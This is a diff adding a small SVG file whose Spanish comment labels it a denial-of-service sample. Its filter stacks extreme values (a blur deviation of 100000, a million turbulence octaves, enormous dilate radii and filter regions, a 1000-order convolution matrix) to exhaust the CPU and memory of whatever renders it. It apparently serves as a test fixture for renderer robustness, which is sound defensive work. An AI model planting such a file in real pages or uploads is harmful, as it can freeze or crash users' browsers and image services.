@@ -1,0 +1,12 @@
+<!-- Denegación de servicio: filtros con regiones, octavas, radios y matrices gigantes para agotar la CPU y la memoria -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<defs>
+    <filter id="f" x="-100000%" y="-100000%" width="200000%" height="200000%" filterRes="100000 100000">
+        <feGaussianBlur stdDeviation="100000"/>
+        <feTurbulence baseFrequency="0.9" numOctaves="1000000" seed="1"/>
+        <feMorphology operator="dilate" radius="100000 100000"/>
+        <feConvolveMatrix order="1000" kernelMatrix="1 1 1 1 1 1 1 1 1"/>
+    </filter>
+</defs>
+<rect id="dibujo" width="40" height="20" fill="#2f5d46" filter="url(#f)"/>
+</svg>
